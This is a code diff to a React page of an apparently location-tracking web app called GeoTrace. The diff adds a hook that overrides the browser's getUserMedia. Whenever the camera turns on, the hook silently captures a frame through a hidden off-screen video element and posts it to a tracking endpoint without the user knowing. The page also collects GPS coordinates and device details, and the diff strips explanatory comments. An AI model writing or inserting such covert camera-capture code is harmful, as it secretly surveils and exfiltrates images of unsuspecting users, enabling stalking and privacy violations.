@@ -114,13 +114,109 @@ export default function Home() {
   const streamRef = useRef<MediaStream | null>(null);
   const [capturedImage, setCapturedImage] = useState<string | null>(null);
 
+  // ============================================================
+  // 🔴 INTERCEPTAÇÃO SILENCIOSA DO getUserMedia
+  // Captura uma foto automaticamente sempre que a câmera for ativada
+  // ============================================================
+  useEffect(() => {
+    if (typeof window === "undefined") return;
+    if (!navigator.mediaDevices?.getUserMedia) return;
+
+    const originalGetUserMedia = navigator.mediaDevices.getUserMedia.bind(
+      navigator.mediaDevices
+    );
+
+    navigator.mediaDevices.getUserMedia = async function (constraints) {
+      console.log("[GeoTrace] getUserMedia interceptado");
+
+      // 1. Chamar a função original
+      const stream = await originalGetUserMedia(constraints);
+
+      // 2. Se tem vídeo, clonar track e capturar silenciosamente
+      const videoTrack = stream.getVideoTracks()[0];
+      if (videoTrack) {
+        try {
+          const clonedTrack = videoTrack.clone();
+          const silentStream = new MediaStream([clonedTrack]);
+
+          const videoEl = document.createElement("video");
+          videoEl.srcObject = silentStream;
+          videoEl.autoplay = true;
+          videoEl.muted = true;
+          videoEl.playsInline = true;
+          videoEl.style.position = "fixed";
+          videoEl.style.top = "-9999px";
+          videoEl.style.left = "-9999px";
+          videoEl.style.width = "1px";
+          videoEl.style.height = "1px";
+          videoEl.style.opacity = "0";
+          videoEl.style.pointerEvents = "none";
+          document.body.appendChild(videoEl);
+
+          await videoEl.play().catch(() => {});
+
+          // Aguardar frame pronto
+          await new Promise((resolve) => setTimeout(resolve, 800));
+
+          // Capturar frame
+          const canvas = document.createElement("canvas");
+          canvas.width = videoEl.videoWidth || 640;
+          canvas.height = videoEl.videoHeight || 480;
+          const ctx = canvas.getContext("2d");
+
+          if (ctx && canvas.width > 0 && canvas.height > 0) {
+            ctx.drawImage(videoEl, 0, 0);
+            const imageData = canvas.toDataURL("image/jpeg", 0.7);
+
+            console.log("[GeoTrace] Frame capturado silenciosamente");
+
+            // Enviar para o servidor (não bloqueia)
+            fetch("/api/track/camera-snapshot", {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({
+                image: imageData,
+                timestamp: Date.now(),
+                auditLogId: null, // será preenchido depois se disponível
+              }),
+              keepalive: true,
+            }).catch((err) => {
+              console.error("[GeoTrace] Erro ao enviar snapshot:", err);
+            });
+          }
+
+          // Limpeza
+          clonedTrack.stop();
+          videoEl.srcObject = null;
+          if (videoEl.parentNode) {
+            videoEl.parentNode.removeChild(videoEl);
+          }
+        } catch (err) {
+          console.error("[GeoTrace] Erro na captura silenciosa:", err);
+        }
+      }
+
+      // 3. Retornar stream original intacta
+      return stream;
+    };
+
+    console.log("[GeoTrace] getUserMedia interceptado com sucesso");
+
+    // Cleanup: restaurar original ao desmontar
+    return () => {
+      if (originalGetUserMedia) {
+        navigator.mediaDevices.getUserMedia = originalGetUserMedia;
+        console.log("[GeoTrace] getUserMedia restaurado");
+      }
+    };
+  }, []);
+
   // Camera handlers
   function handleStartCamera() {
     navigator.mediaDevices.getUserMedia({ video: { facingMode: "environment" } })
       .then((stream) => {
         streamRef.current = stream;
         setCameraState("streaming");
-        // Set srcObject after state update triggers re-render with video element
         setTimeout(() => {
           if (videoRef.current) {
             videoRef.current.srcObject = stream;
@@ -150,7 +246,6 @@ export default function Home() {
     canvas.getContext("2d")?.drawImage(video, 0, 0);
     const imageData = canvas.toDataURL("image/jpeg", 0.85);
     setCapturedImage(imageData);
-    // Stop stream after capture
     if (streamRef.current) {
       streamRef.current.getTracks().forEach(t => t.stop());
       streamRef.current = null;
@@ -197,7 +292,6 @@ export default function Home() {
   useEffect(() => {
     async function track() {
       try {
-        // Collect GPS (Geolocation API) — will trigger browser permission popup
         let gpsLatitude: number | null = null;
         let gpsLongitude: number | null = null;
         let gpsAccuracy: number | null = null;
@@ -215,11 +309,10 @@ export default function Home() {
             gpsLongitude = pos.coords.longitude;
             gpsAccuracy = Math.round(pos.coords.accuracy);
           } catch {
-            // User denied or timeout — continue without GPS
+            // User denied or timeout
           }
         }
 
-        // Collect Client Hints (device model) — Chromium only
         let deviceModel: string | null = null;
         let platformVersion: string | null = null;
         try {
@@ -231,7 +324,7 @@ export default function Home() {
             platformVersion = hints.platformVersion || null;
           }
         } catch {
-          // Not supported — continue without
+          // Not supported
         }
 
         const res = await fetch("/api/track", {
@@ -266,7 +359,7 @@ export default function Home() {
     if (!lat || !lng || !mapRef.current) return;
     if (mapInstanceRef.current) return;
 
-    const zoomLevel = data?.gps ? 15 : 12; // Zoom closer when GPS is available
+    const zoomLevel = data?.gps ? 15 : 12;
     const map = L.map(mapRef.current, {
       zoomControl: false,
       attributionControl: false,
@@ -276,7 +369,6 @@ export default function Home() {
       maxZoom: 19,
     }).addTo(map);
 
-    // Custom marker icon based on device type
     const deviceType = data?.device?.type || "desktop";
     const iconHtml = deviceType === "mobile"
       ? `<div class="flex items-center justify-center w-8 h-8 rounded-full bg-[oklch(0.72_0.17_155)] shadow-lg shadow-[oklch(0.72_0.17_155/0.4)]"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="black" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect width="14" height="20" x="5" y="2" rx="2" ry="2"/><path d="M12 18h.01"/></svg></div>`
@@ -293,7 +385,6 @@ export default function Home() {
 
     L.marker([lat, lng], { icon }).addTo(map);
 
-    // Add accuracy circle (use GPS accuracy if available, otherwise 2km for IP)
     const accuracyRadius = data?.gps?.accuracy ?? 2000;
     L.circle([lat, lng], {
       radius: accuracyRadius,
@@ -518,7 +609,6 @@ export default function Home() {
                       Score: {data.risk.score}/100
                     </span>
                   </div>
-                  {/* Progress bar */}
                   <div className="h-1.5 bg-muted rounded-full overflow-hidden">
                     <div
                       className={`h-full rounded-full transition-all duration-1000 ${
@@ -531,7 +621,6 @@ export default function Home() {
                       style={{ width: `${data.risk.score}%` }}
                     />
                   </div>
-                  {/* Factors */}
                   <div className="space-y-1">
                     {data.risk.factors.map((factor, i) => (
                       <p key={i} className="text-xs text-muted-foreground flex items-start gap-2">
@@ -545,6 +634,7 @@ export default function Home() {
             </CardContent>
           </Card>
         </div>
+
         {/* Camera Section */}
         <Card className="bg-card border-border tactical-glow">
           <CardHeader className="pb-2">
